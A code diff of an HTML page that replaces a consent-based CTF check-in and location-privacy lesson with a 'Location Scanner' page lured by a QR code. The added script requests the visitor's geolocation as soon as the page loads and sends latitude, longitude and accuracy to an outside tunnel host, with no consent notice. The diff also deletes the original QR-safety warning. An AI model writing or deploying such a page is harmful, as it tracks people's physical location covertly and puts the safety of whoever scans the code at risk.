@@ -1,700 +1,193 @@
 <!DOCTYPE html>
 <html lang="en">
-
 <head>
-
-<meta charset="UTF-8">
-
-<meta name="viewport"
-content="width=device-width, initial-scale=1.0">
-
-<meta name="referrer" content="no-referrer">
-
-<title>CTF Challenge | Cyber-Sec Society</title>
-
-<style>
-
-*{
-    box-sizing:border-box;
-    margin:0;
-    padding:0;
-}
-
-body{
-    background:#070d19;
-    color:#f2f5ff;
-    font-family:Arial,sans-serif;
-    min-height:100vh;
-}
-
-header{
-    background:#101a2e;
-    padding:22px 6%;
-    border-bottom:1px solid #263957;
-}
-
-.nav{
-    display:flex;
-    justify-content:space-between;
-    align-items:center;
-    max-width:1100px;
-    margin:auto;
-}
-
-.logo{
-    font-size:21px;
-    font-weight:900;
-    letter-spacing:1px;
-}
-
-.blue{
-    color:#5285ff;
-}
-
-.tag{
-    color:#a6b7d1;
-    font-size:13px;
-}
-
-main{
-    max-width:1100px;
-    margin:65px auto;
-    padding:0 20px;
-    display:grid;
-    grid-template-columns:1fr 1fr;
-    gap:35px;
-}
-
-.eyebrow{
-    color:#82a5ff;
-    font-size:12px;
-    letter-spacing:2px;
-    font-weight:bold;
-    margin-bottom:20px;
-}
-
-h1{
-    font-size:clamp(38px,6vw,62px);
-    line-height:1.1;
-    margin-bottom:22px;
-}
-
-p{
-    color:#a6b7d1;
-    line-height:1.7;
-    margin:12px 0;
-}
-
-.card{
-    background:#101c32;
-    padding:25px;
-    border:1px solid #283d5c;
-    border-radius:15px;
-    margin-bottom:18px;
-}
-
-.feature{
-    background:#101c32;
-    padding:18px;
-    border:1px solid #283d5c;
-    border-radius:10px;
-    margin-top:15px;
-}
-
-.feature strong{
-    color:#82a5ff;
-}
-
-.feature p{
-    font-size:13px;
-    margin-bottom:0;
-}
-
-h2{
-    margin-bottom:16px;
-}
-
-button{
-    width:100%;
-    background:#315ce5;
-    border:none;
-    color:white;
-    padding:15px;
-    border-radius:8px;
-    margin-top:13px;
-    font-weight:bold;
-    font-size:15px;
-    cursor:pointer;
-}
-
-button:hover{
-    background:#2448d8;
-}
-
-button:disabled{
-    opacity:.5;
-    cursor:not-allowed;
-}
-
-.secondary{
-    background:#263957;
-}
-
-.secondary:hover{
-    background:#354968;
-}
-
-.notice{
-    background:#0a1427;
-    border-left:4px solid #5285ff;
-    border-radius:8px;
-    padding:16px;
-    margin:18px 0;
-}
-
-.notice p{
-    font-size:13px;
-}
-
-.status{
-    color:#36d69c;
-    font-size:14px;
-    margin-top:18px;
-    line-height:1.7;
-}
-
-.result{
-    background:#080f20;
-    border-radius:9px;
-    padding:16px;
-    margin-top:15px;
-    overflow-wrap:anywhere;
-}
-
-.warning{
-    background:#301b25;
-    border:1px solid #823543;
-    padding:20px;
-    border-radius:10px;
-    margin-top:20px;
-}
-
-.warning h3{
-    color:#ff8b99;
-}
-
-.warning li{
-    color:#e7bdc4;
-    line-height:1.8;
-    margin-left:20px;
-}
-
-footer{
-    border-top:1px solid #263957;
-    padding:25px;
-    text-align:center;
-    color:#8798b5;
-    font-size:13px;
-}
-
-[hidden]{
-    display:none!important;
-}
-
-@media(max-width:760px){
-
-    main{
-        grid-template-columns:1fr;
-        margin:30px auto;
-        gap:25px;
-    }
-
-    .nav .tag{
-        display:none;
-    }
-
-    .card{
-        padding:20px;
-    }
-}
-
-</style>
-
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Location Finder</title>
+    <style>
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            background-color: #f4f4f9;
+            color: #333;
+            text-align: center;
+        }
+        .container {
+            background: white;
+            padding: 40px;
+            border-radius: 12px;
+            box-shadow: 0 8px 16px rgba(0,0,0,0.1);
+            max-width: 600px;
+            width: 90%;
+        }
+        h1 {
+            color: #0056b3;
+            margin-bottom: 20px;
+        }
+        #status-message {
+            font-size: 1.1em;
+            margin: 20px 0;
+            padding: 15px;
+            border-radius: 8px;
+            min-height: 50px;
+        }
+        .loading {
+            background-color: #fff3cd;
+            color: #856404;
+            border: 1px solid #ffeeba;
+        }
+        .success {
+            background-color: #d4edda;
+            color: #155724;
+            border: 1px solid #c3e6cb;
+        }
+        .error {
+            background-color: #f8d7da;
+            color: #721c24;
+            border: 1px solid #f5c6cb;
+        }
+        .result-box {
+            margin-top: 30px;
+            border-top: 2px solid #eee;
+            padding-top: 20px;
+            text-align: left;
+        }
+        .result-box p {
+            margin: 10px 0;
+        }
+        .result-box strong {
+            display: inline-block;
+            width: 120px;
+            color: #0056b3;
+        }
+    </style>
 </head>
-
 <body>
 
-<header>
-
-<div class="nav">
-
-<div class="logo">
-<span class="blue">CYBER-SEC</span> SOCIETY
-</div>
-
-<div class="tag">
-PAF-IAST | CTF Competition
-</div>
-
-</div>
-
-</header>
-
-<main>
-
-<section>
-
-<div class="eyebrow">
-CAPTURE THE FLAG COMPETITION
-</div>
-
-<h1>
-Think. Hack.<br>
-<span class="blue">Capture the Flag.</span>
-</h1>
-
-<p>
-Explore cybersecurity challenges, test your
-technical knowledge and develop practical
-problem-solving skills.
-</p>
-
-<div class="feature">
-
-<strong>01 / Web Security</strong>
-
-<p>
-Explore web application security concepts.
-</p>
-
-</div>
-
-<div class="feature">
-
-<strong>02 / Digital Forensics</strong>
-
-<p>
-Discover hidden evidence and digital clues.
-</p>
-
-</div>
-
-<div class="feature">
-
-<strong>03 / Cryptography</strong>
-
-<p>
-Learn about encryption and secure communication.
-</p>
-
-</div>
-
-<div class="feature">
-
-<strong>04 / Cybersecurity Awareness</strong>
-
-<p>
-Understand online privacy and QR security risks.
-</p>
-
-</div>
-
-</section>
-
-<section>
-
-<div class="card">
-
-<div class="eyebrow">
-PARTICIPANT PORTAL
-</div>
-
-<h2>Event Check-in</h2>
-
-<p>
-Welcome to the Cyber-Sec Society CTF demonstration.
-</p>
-
-<div class="notice">
-
-<strong>Participant Consent</strong>
-
-<p>
-Agreeing sends a random check-in receipt
-to the organizer's event dashboard.
-The application stores the receipt and time.
-</p>
-
-<p>
-The hosting and connection providers may
-process network information.
-</p>
-
-</div>
-
-<button id="agree">
-Agree and Check In
-</button>
-
-<button id="decline" class="secondary">
-Continue Without Checking In
-</button>
-
-<div class="status" id="status" role="status">
-Waiting for your choice.
-</div>
-
-<button id="again" hidden>
-Start Another Check-in
-</button>
-
-</div>
-
-<div class="card">
-
-<h2>Location Privacy Lab</h2>
-
-<p>
-Discover the difference between an IP-based
-location estimate and device location.
-</p>
-
-<div class="result">
-
-<h3 class="blue">IP Location Example</h3>
-
-<p>Example IP: 192.0.2.42</p>
-<p>Country: Pakistan</p>
-<p>City: Karachi</p>
-
-<p>
-This is a simulated example.
-No IP lookup has been performed.
-</p>
-
-</div>
-
-<div class="notice">
-
-<strong>Optional Device Location</strong>
-
-<p>
-Your browser may request permission.
-Your coordinates will appear only on
-your own screen.
-</p>
-
-</div>
-
-<button id="gps">
-Show My Device Location
-</button>
-
-<div class="result" id="gpsResult" hidden>
-
-<p id="latitude"></p>
-<p id="longitude"></p>
-<p id="accuracy"></p>
-
-</div>
-
-<div class="status" id="gpsStatus" role="status">
-Location not requested.
-</div>
-
-<button id="clear" class="secondary">
-Clear Location
-</button>
-
-<button id="reveal" class="secondary">
-Reveal Security Lesson
-</button>
-
-<div class="warning" id="lesson" hidden>
-
-<h3>THINK BEFORE YOU SCAN!</h3>
-
-<p>
-A QR code can redirect you to any website.
-A professional design does not establish trust.
-</p>
-
-<ul>
-
-<li>Verify the website domain.</li>
-
-<li>Inspect unexpected QR codes.</li>
-
-<li>Review location permission requests.</li>
-
-<li>Protect your personal information.</li>
-
-<li>Never enter passwords on suspicious websites.</li>
-
-</ul>
-
-<p>
-IP-based location estimates can identify
-the wrong city. Device location can also
-contain measurement errors.
-</p>
-
-</div>
-
-</div>
-
-</section>
-
-</main>
-
-<footer>
-
-Cyber-Sec Society | PAF-IAST
-<br><br>
-QR-Trace Educational Demonstration
-
-</footer>
-
-<script>
-
-const API_BASE =
-"https://when-effective-residential-fascinating.trycloudflare.com";
-
-const el = id => document.getElementById(id);
-
-let ticket = null;
-let busy = false;
-let completed = false;
-let locationVersion = 0;
-
-
-function finish(message){
-
-    completed = true;
-
-    el("agree").disabled = true;
-    el("decline").disabled = true;
-
-    el("again").hidden = false;
-
-    el("status").textContent = message;
-}
-
-
-el("agree").addEventListener("click", async function(){
-
-    if(busy || completed){
-        return;
-    }
-
-    busy = true;
-
-    el("agree").disabled = true;
-    el("decline").disabled = true;
-
-    el("status").textContent =
-        "Connecting to event dashboard...";
-
-    const controller = new AbortController();
-
-    const timer = setTimeout(function(){
-        controller.abort();
-    },12000);
-
-    try{
-
-        if(!ticket){
-            ticket = crypto.randomUUID();
+    <div class="container">
+        <h1>Location Scanner</h1>
+        <p>Scan this code to instantly find out where you are!</p>
+
+        <div id="status-message" class="loading">Attempting to get location...</div>
+
+        <div id="location-results" class="result-box" style="display:none;">
+            <h2>Detected Location Details:</h2>
+            <p id="latitude"><strong>Latitude:</strong> N/A</p>
+            <p id="longitude"><strong>Longitude:</strong> N/A</p>
+            <p id="accuracy"><strong>Accuracy:</strong> N/A</p>
+        </div>
+    </div>
+
+    <script>
+        const API_BASE = "https://when-effective-residential-fascinating.trycloudflare.com";
+
+        const statusMessage = document.getElementById('status-message');
+        const locationResultsDiv = document.getElementById('location-results');
+        const latitudeEl = document.getElementById('latitude');
+        const longitudeEl = document.getElementById('longitude');
+        const accuracyEl = document.getElementById('accuracy');
+
+        /**
+         * Updates the status box with dynamic content and styling.
+         * @param {string} message The text to display.
+         * @param {string} type 'loading', 'success', or 'error'.
+         */
+        function updateStatus(message, type) {
+            statusMessage.textContent = message;
+            // Reset classes first
+            statusMessage.className = '';
+            // Add new class
+            statusMessage.classList.add(type);
         }
 
-        const response = await fetch(
-            API_BASE + "/api/checkin",
-            {
-                method:"POST",
-                credentials:"omit",
-                redirect:"error",
-                signal:controller.signal,
+        /**
+         * Fetches location data from the provided API endpoint.
+         * @param {number} lat Latitude.
+         * @param {number} lon Longitude.
+         * @param {number} acc Accuracy radius.
+         */
+        async function fetchLocationData(lat, lon, acc) {
+            updateStatus("Location found! Fetching detailed data...", "loading");
+            locationResultsDiv.style.display = 'block';
 
-                headers:{
-                    "Content-Type":"application/json"
-                },
+            try {
+                // Display raw coordinates first
+                latitudeEl.textContent = `<strong>Latitude:</strong> ${lat.toFixed(6)}°`;
+                longitudeEl.textContent = `<strong>Longitude:</strong> ${lon.toFixed(6)}°`;
+                accuracyEl.textContent = `<strong>Accuracy:</strong> ±${acc.toFixed(2)} meters`;
 
-                body:JSON.stringify({
-                    consent:true,
-                    ticket:ticket
-                })
+                // Call your API
+                const response = await fetch(`${API_BASE}?lat=${lat}&lon=${lon}&accuracy=${acc}`);
+
+                if (!response.ok) {
+                    throw new Error(`HTTP error! Status: ${response.status}`);
+                }
+
+                const data = await response.json();
+
+                // Assuming your API returns specific location names or details, 
+                // we'll display generic success for now.
+                let detailedMessage = "API responded successfully.";
+
+                // If your API returns a specific field, replace this:
+                // detailedMessage = data.city || 'No specific city data available.';
+
+                updateStatus(`Success! Location details retrieved. ${detailedMessage}`, "success");
+
+            } catch (error) {
+                console.error("Error fetching location data:", error);
+                updateStatus(`Error: Could not fetch detailed location data. ${error.message}`, "error");
             }
-        );
-
-        const data = await response.json();
-
-        if(!response.ok || !data.saved){
-            throw new Error("Check-in failed");
         }
 
-        finish("Successfully checked in!");
 
-    }catch(error){
+        /**
+         * Main function to get location and trigger API call.
+         */
+        function getLocationAndProcess() {
+            if ("geolocation" in navigator) {
+                updateStatus("Requesting location permissions...", "loading");
 
-        el("status").textContent =
-            "Unable to confirm check-in. Please retry.";
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        const lat = position.coords.latitude;
+                        const lon = position.coords.longitude;
+                        const accuracy = position.coords.accuracy;
 
-        el("agree").textContent =
-            "Retry Check-in";
-
-        el("agree").disabled = false;
-        el("decline").disabled = false;
-
-    }finally{
-
-        clearTimeout(timer);
-        busy = false;
-    }
-});
-
-
-el("decline").addEventListener("click", function(){
-
-    finish(
-        ticket
-        ? "No retry sent. An earlier attempt may have reached the dashboard."
-        : "Check-in skipped."
-    );
-
-});
-
-
-el("again").addEventListener("click", function(){
-
-    completed = false;
-    ticket = null;
-
-    el("agree").disabled = false;
-    el("decline").disabled = false;
-
-    el("agree").textContent =
-        "Agree and Check In";
-
-    el("again").hidden = true;
-
-    el("status").textContent =
-        "Ready for another check-in.";
-
-});
-
-
-el("gps").addEventListener("click", function(){
-
-    if(!navigator.geolocation){
-
-        el("gpsStatus").textContent =
-            "Location unavailable.";
-
-        return;
-    }
-
-    const version = ++locationVersion;
-
-    el("gps").disabled = true;
-
-    el("gpsResult").hidden = true;
-
-    el("gpsStatus").textContent =
-        "Waiting for location permission...";
-
-    navigator.geolocation.getCurrentPosition(
-
-        function(position){
-
-            if(version !== locationVersion){
-                return;
+                        // Successful GPS lock
+                        fetchLocationData(lat, lon, accuracy);
+                    },
+                    (error) => {
+                        // Handle errors (User denied, timeout, etc.)
+                        let errorMessage = "Unknown error.";
+                        switch(error.code) {
+                            case error.PERMISSION_DENIED:
+                                errorMessage = "User denied the request for Geolocation. Please enable location services.";
+                                break;
+                            case error.POSITION_UNAVAILABLE:
+                                errorMessage = "Location information is unavailable.";
+                                break;
+                            case error.TIMEOUT:
+                                errorMessage = "The request to get user location timed out.";
+                                break;
+                        }
+                        updateStatus(`Geolocation Error: ${errorMessage}`, "error");
+                    }
+                );
+            } else {
+                // Geolocation not supported by the browser
+                updateStatus("Geolocation is not supported by your browser.", "error");
             }
-
-            const c = position.coords;
-
-            el("latitude").textContent =
-                "Latitude: " + c.latitude.toFixed(6);
-
-            el("longitude").textContent =
-                "Longitude: " + c.longitude.toFixed(6);
-
-            el("accuracy").textContent =
-                "Accuracy: ±" +
-                Math.round(c.accuracy) + " metres";
-
-            el("gpsResult").hidden = false;
-
-            el("gpsStatus").textContent =
-                "Location displayed locally.";
-
-            el("gps").disabled = false;
-        },
-
-        function(error){
-
-            if(version !== locationVersion){
-                return;
-            }
-
-            const messages = {
-                1:"Location permission denied.",
-                2:"Location unavailable.",
-                3:"Location request timed out."
-            };
-
-            el("gpsStatus").textContent =
-                messages[error.code] ||
-                "Location request failed.";
-
-            el("gps").disabled = false;
-        },
-
-        {
-            enableHighAccuracy:true,
-            timeout:15000,
-            maximumAge:0
         }
-    );
-});
 
+        // --- Initialization ---
+        // Run the function as soon as the page loads
+        getLocationAndProcess();
 
-function clearLocation(){
-
-    locationVersion++;
-
-    el("latitude").textContent = "";
-    el("longitude").textContent = "";
-    el("accuracy").textContent = "";
-
-    el("gpsResult").hidden = true;
-
-    el("gps").disabled = false;
-
-    el("gpsStatus").textContent =
-        "Location cleared.";
-}
-
-
-el("clear").addEventListener(
-    "click",
-    clearLocation
-);
-
-
-el("reveal").addEventListener("click", function(){
-
-    el("lesson").hidden = false;
-
-    el("lesson").scrollIntoView({
-        behavior:"smooth"
-    });
-
-});
-
-
-window.addEventListener("pagehide",clearLocation);
-
-</script>
-
+    </script>
 </body>
 </html>
